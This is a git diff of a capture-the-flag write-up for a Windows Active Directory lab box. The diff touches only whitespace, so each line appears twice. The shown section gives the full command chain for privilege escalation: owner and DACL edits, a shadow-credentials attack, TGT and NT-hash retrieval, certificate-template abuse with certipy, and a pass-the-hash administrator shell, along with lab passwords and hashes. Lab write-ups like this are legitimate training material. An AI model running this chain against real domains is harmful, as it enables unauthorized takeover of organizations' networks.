@@ -62,33 +62,33 @@ As is common in real life Windows pentests, you will start this box with credent
 
 **USER FLAG PWNED!**
 
-Now for the system (Administrator) flag it's starting to be a bit tricky.
-We can try to use impacket-secretsdump and impacket-psexec or impacket-GetUserSPNs and crack the password using the hashes, but none of those techniques has successfully results.
-At this pooint looks like we're stuck BUT maybe we are just not seeing hidden information of the accounts and objects we already have.
+Now for the system (Administrator) flag it's starting to be a bit tricky.  
+We can try to use impacket-secretsdump and impacket-psexec or impacket-GetUserSPNs and crack the password using the hashes, but none of those techniques has successfully results.  
+At this pooint looks like we're stuck BUT maybe we are just not seeing hidden information of the accounts and objects we already have.  
 This is where Bloodhound can save your life. With Bloodhound we can view relations, information, vulnerabilities, etc of the AD objects we already have.
-Making a dump of the information and using it on Bloodhound we found that the user **"ryan"** has **WriteOwner** relationship above **"ca_svc"** account and this can we abused with some techniques.
-Looking **ca_svc** information on Bloodhound we can see it's member of **"cert publishers"** group. Maybe using this account we can see if there are certificates misconfigured and by the account name it seems to be some kind of certificates manager/service, but for this we need a password or hash to use **"certipy-ad"**.
+Making a dump of the information and using it on Bloodhound we found that the user **"ryan"** has **WriteOwner** relationship above **"ca_svc"** account and this can we abused with some techniques.  
+Looking **ca_svc** information on Bloodhound we can see it's member of **"cert publishers"** group. Maybe using this account we can see if there are certificates misconfigured and by the account name it seems to be some kind of certificates manager/service, but for this we need a password or hash to use **"certipy-ad"**.  
 Following the Bloodhound recommendations for Linux Abuse, first of all we need to edit the owner and rights of the **"ca_svc"** using **"ryan"**.
 1. ``impacket-owneredit -action write -new-owner ryan -target ca_svc sequel.htb/ryan:WqSZAF6CysDQbGb3``
-   ``impacket-dacledit -action write -rights FullControl -principal ryan -target ca_svc sequel.htb/ryan:WqSZAF6CysDQbGb3``
-   Now we can try any of the Bloodhound abuse recommendations, using kerberoasting doesn't seem to be a good choice because we'll need to crack the password with the hash later.
-   Doing a "Force Password Change" and then using the account will work but be careful with password changes because this can impact on services or configurations on the operating system and cause errors.
+   ``impacket-dacledit -action write -rights FullControl -principal ryan -target ca_svc sequel.htb/ryan:WqSZAF6CysDQbGb3``  
+   Now we can try any of the Bloodhound abuse recommendations, using kerberoasting doesn't seem to be a good choice because we'll need to crack the password with the hash later.  
+   Doing a "Force Password Change" and then using the account will work but be careful with password changes because this can impact on services or configurations on the operating system and cause errors.  
    Finnally, doing a "Shadow credential attack" seems to be the best choice.
-2. After edited the owner and rights we can proceed with:
-   ``pywhisker -d sequel.htb -u ryan -p WqSZAF6CysDQbGb3 --target "ca_svc" --action "add"``
+2. After edited the owner and rights we can proceed with:  
+   ``pywhisker -d sequel.htb -u ryan -p WqSZAF6CysDQbGb3 --target "ca_svc" --action "add"``  
    This will export "ca_svc" certificates to use later to obtain a TGT.
-3. ``gettgtpkinit -cert-pem namecaexported_cert.pem -key-pem namecaexported_priv.pem sequel.htb/ca_svc ca_svc.ccache``
-   Obtained **TGT** and **AS-REP encryption key**
+3. ``gettgtpkinit -cert-pem namecaexported_cert.pem -key-pem namecaexported_priv.pem sequel.htb/ca_svc ca_svc.ccache``  
+   Obtained **TGT** and **AS-REP encryption key**  
    ``export KRB5CCNAME=ca_svc.ccache``
-4. ``getnthash -key 89094d6d21e9b86e1c0b3b541431ca344171453c6ae71270d4fd7de696a31146 sequel.htb/CA_SVC``
+4. ``getnthash -key 89094d6d21e9b86e1c0b3b541431ca344171453c6ae71270d4fd7de696a31146 sequel.htb/CA_SVC``  
    Obtained **"ca_svc"** NT hash. Now we can use **"certipy-ad"** with this hash.
-5. ``certipy-ad find -vulnerable -u ca_svc@sequel.htb -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -dc-ip 10.10.11.51 -stdout``
+5. ``certipy-ad find -vulnerable -u ca_svc@sequel.htb -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -dc-ip 10.10.11.51 -stdout``  
    Found vulnerable certificate called **"DunderMifflinAuthentication"**
-6. Using this template and "ca_svc" we can request the administrator certificate
+6. Using this template and "ca_svc" we can request the administrator certificate  
    ``certipy-ad req -username 'ca_svc@sequel.htb' -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -ca sequel-DC01-CA -target DC01.sequel.htb -template DunderMifflinAuthentication -upn administrator@sequel.htb -dc-ip 10.10.11.51``
-7. Now we can authenticate with the exported certificate to get the password hash
+7. Now we can authenticate with the exported certificate to get the password hash  
    ``certipy-ad auth -pfx administrator.pfx -domain sequel.htb``
-8. Finnally we can use this hash to login as administrator
+8. Finnally we can use this hash to login as administrator  
    ``impacket-psexec sequel.htb/administrator@10.10.11.51 -hashes 7a8d4e04986afa8ed4060f75e5a0b3ff:7a8d4e04986afa8ed4060f75e5a0b3ff``  
    Now you have shell access as **Administrator**, only left get the content of the system flag in Administrator home folder.
 
